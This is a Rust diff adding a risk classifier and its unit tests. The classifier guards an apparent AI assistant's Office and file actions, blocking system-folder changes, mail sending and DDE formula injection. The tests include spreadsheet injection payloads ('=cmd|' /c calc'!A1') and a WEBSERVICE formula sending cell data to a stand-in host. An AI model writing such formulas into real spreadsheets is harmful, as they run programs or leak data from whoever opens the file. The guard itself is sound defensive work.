@@ -578,6 +578,101 @@ fn lookup_var(var: &str) -> Option<String> {
     }
 }
 
+/// One typed app action (Office automation or a file action from foxy-apps), described by plain facts so the guard
+/// needs no knowledge of the apps themselves.
+#[derive(Clone, Copy, Debug)]
+pub struct AppAction<'a> {
+    /// The tool name, e.g. "files_move", "excel_write".
+    pub tool: &'a str,
+    /// The tool's own risk hint: read = Safe, write = Notice, delete = Approve.
+    pub hint: Risk,
+    /// Full paths of the files and folders the action creates, changes or removes.
+    pub paths: &'a [String],
+    /// Text the action writes that could act by itself (Excel values and formulas).
+    pub content: &'a str,
+    /// It would replace existing data: a file, or non-empty cells.
+    pub overwrites: bool,
+}
+
+/// Extensions of files that run code when opened, on top of the script and installer ones.
+const PROGRAM_EXTENSIONS: &[&str] = &["exe", "com", "pif", "cpl", "lnk", "dll", "url"];
+
+/// Folders whose content starts with Windows (lowercase).
+const STARTUP_FOLDERS: &[&str] = &[r"\start menu\programs\startup", r"\menu démarrer\programmes\démarrage"];
+
+/// Why a path must never be changed by an app action: Windows and program folders.
+fn protected_path(path: &str) -> Option<&'static str> {
+    let p = path.to_lowercase().replace('/', "\\");
+    let windir = lookup_var("SystemRoot").unwrap_or_else(|| r"C:\Windows".into()).to_lowercase();
+    if p == windir || p.starts_with(&format!("{windir}\\")) {
+        return Some("a Windows system folder");
+    }
+    if p.contains(r":\program files") || p.contains(r":\programdata") {
+        return Some("a program folder");
+    }
+    None
+}
+
+/// Spreadsheet content that reaches outside the workbook: DDE links run programs ("=cmd|' /c calc'!A1"), and a
+/// few functions send data out or call code.
+fn formula_concern(content: &str) -> Option<Verdict> {
+    for line in content.lines().map(str::trim) {
+        let lower = line.to_lowercase();
+        let formula = lower.starts_with(['=', '+', '-', '@']);
+        if formula && lower.contains('|') && lower.contains('!') {
+            return Some(Verdict::new(Risk::Blocked, format!("\"{}\" is a DDE link that can run programs", foxy_core::clip(line, 60))));
+        }
+        if formula
+            && let Some(f) = ["webservice(", "rtd(", "call(", "register.id(", "exec("].iter().find(|f| lower.contains(*f))
+        {
+            return Some(Verdict::new(
+                Risk::Approve,
+                format!("the formula \"{}\" uses {} (it can send data out or run code)", foxy_core::clip(line, 60), f.trim_end_matches('(').to_uppercase()),
+            ));
+        }
+    }
+    None
+}
+
+/// A typed app action (see [`AppAction`]). Sending mail and touching system folders are blocked; deletes (to the
+/// Recycle Bin), overwrites, risky formulas, and new programs or Startup entries need approval; the rest follows the
+/// tool's hint, capped at Notice.
+pub fn classify_app_action(a: &AppAction) -> Verdict {
+    let tool = a.tool.to_lowercase();
+    if tool.contains("send") {
+        return Verdict::new(Risk::Blocked, "mail is only sent from the draft window, with your OK");
+    }
+    if a.hint > Risk::Safe
+        && let Some((path, why)) = a.paths.iter().find_map(|p| protected_path(p).map(|why| (p, why)))
+    {
+        return Verdict::new(Risk::Blocked, format!("{} would change {path}, {why}", a.tool));
+    }
+    if let Some(v) = formula_concern(a.content) {
+        return v;
+    }
+    if a.hint >= Risk::Approve || tool.ends_with("delete") {
+        let what = a.paths.first().map_or("it".to_string(), |p| p.clone());
+        return Verdict::new(Risk::Approve, format!("{} moves {what} to the Recycle Bin", a.tool));
+    }
+    if a.overwrites {
+        let what = a.paths.last().map_or("existing data".to_string(), |p| p.clone());
+        return Verdict::new(Risk::Approve, format!("{} replaces {what}", a.tool));
+    }
+    if a.hint > Risk::Safe {
+        for p in a.paths {
+            let lower = p.to_lowercase().replace('/', "\\");
+            if STARTUP_FOLDERS.iter().any(|s| lower.contains(s)) {
+                return Verdict::new(Risk::Approve, format!("{p} is in the Startup folder: it would run at every sign-in"));
+            }
+            let ext = extension(p);
+            if RISKY_EXTENSIONS.contains(&ext.as_str()) || PROGRAM_EXTENSIONS.contains(&ext.as_str()) {
+                return Verdict::new(Risk::Approve, format!("{} creates or changes {p}, a program or script (.{ext})", a.tool));
+            }
+        }
+    }
+    if a.hint == Risk::Safe { Verdict::safe() } else { Verdict::new(Risk::Notice, "") }
+}
+
 /// Luhn check on 13–19 digits (spaces and dashes ignored).
 fn looks_like_card_number(text: &str) -> bool {
     let digits: Vec<u32> = text.chars().filter(|c| !matches!(c, ' ' | '-')).map(|c| c.to_digit(10)).collect::<Option<_>>().unwrap_or_default();
@@ -970,5 +1065,60 @@ mod tests {
         assert_eq!(combo_keys("LCtrl+RAlt+Del"), vec!["ctrl", "ctrl", "alt", "delete"]);
         assert_eq!(combo_keys("ctrl++"), vec!["ctrl", "+"]);
         assert!(is_inline_command_arg("-Command") && is_inline_command_arg("/C") && !is_inline_command_arg("--new-window"));
+    }
+
+    fn app(tool: &str, hint: Risk, paths: &[&str], content: &str, overwrites: bool) -> Verdict {
+        let paths: Vec<String> = paths.iter().map(|p| p.to_string()).collect();
+        classify_app_action(&AppAction { tool, hint, paths: &paths, content, overwrites })
+    }
+
+    #[test]
+    fn app_reads_and_plain_writes_follow_the_hint() {
+        assert_eq!(app("excel_read", Risk::Safe, &[], "", false).risk, Risk::Safe);
+        assert_eq!(app("files_list", Risk::Safe, &[], "", false).risk, Risk::Safe);
+        assert_eq!(app("excel_write", Risk::Notice, &[], "Name\n=SUM(B2:B9)", false).risk, Risk::Notice);
+        assert_eq!(app("files_copy", Risk::Notice, &[r"C:\Users\k\Desktop\a.pdf"], "", false).risk, Risk::Notice);
+        assert_eq!(app("outlook_draft", Risk::Notice, &[], "", false).risk, Risk::Notice);
+    }
+
+    #[test]
+    fn app_deletes_and_overwrites_need_approval() {
+        let del = app("files_delete", Risk::Approve, &[r"C:\Users\k\Desktop\old.txt"], "", false);
+        assert_eq!(del.risk, Risk::Approve);
+        assert!(del.reason.contains("Recycle Bin"), "{}", del.reason);
+        assert_eq!(app("files_move", Risk::Notice, &[r"C:\a\x.txt", r"C:\b\x.txt"], "", true).risk, Risk::Approve);
+        assert_eq!(app("excel_write", Risk::Notice, &[], "42", true).risk, Risk::Approve);
+        assert_eq!(app("word_save", Risk::Notice, &[r"C:\d\r.docx"], "", true).risk, Risk::Approve);
+    }
+
+    #[test]
+    fn app_actions_never_touch_system_folders_or_send() {
+        for p in [r"C:\Windows\System32\drivers\etc\hosts", r"C:\Program Files\App\app.dll", r"C:\ProgramData\x"] {
+            assert_eq!(app("files_delete", Risk::Approve, &[p], "", false).risk, Risk::Blocked, "{p}");
+            assert_eq!(app("files_copy", Risk::Notice, &[p], "", false).risk, Risk::Blocked, "{p}");
+        }
+        // Reading or listing there is fine.
+        assert_eq!(app("files_list", Risk::Safe, &[r"C:\Windows"], "", false).risk, Risk::Safe);
+        assert_eq!(app("outlook_send", Risk::Notice, &[], "", false).risk, Risk::Blocked);
+    }
+
+    #[test]
+    fn app_formulas_that_reach_out_are_caught() {
+        assert_eq!(app("excel_write", Risk::Notice, &[], "=cmd|' /c calc'!A1", false).risk, Risk::Blocked);
+        assert_eq!(app("excel_write", Risk::Notice, &[], "ok\n+cmd|'/c notepad'!_xlbgnm.A1", false).risk, Risk::Blocked);
+        let ws = app("excel_write", Risk::Notice, &[], "=WEBSERVICE(\"https://x.example/?\"&A1)", false);
+        assert_eq!(ws.risk, Risk::Approve);
+        assert!(ws.reason.contains("WEBSERVICE"), "{}", ws.reason);
+        // Plain text with a pipe is not a formula.
+        assert_eq!(app("excel_write", Risk::Notice, &[], "a | b!", false).risk, Risk::Notice);
+    }
+
+    #[test]
+    fn app_actions_that_plant_programs_need_approval() {
+        let startup = r"C:\Users\k\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\x.txt";
+        assert_eq!(app("files_copy", Risk::Notice, &[startup], "", false).risk, Risk::Approve);
+        assert_eq!(app("files_rename", Risk::Notice, &[r"C:\d\a.txt", r"C:\d\a.bat"], "", false).risk, Risk::Approve);
+        assert_eq!(app("files_move", Risk::Notice, &[r"C:\d\setup.exe", r"C:\e\setup.exe"], "", false).risk, Risk::Approve);
+        assert_eq!(app("files_rename", Risk::Notice, &[r"C:\d\a.txt", r"C:\d\b.txt"], "", false).risk, Risk::Notice);
     }
 }
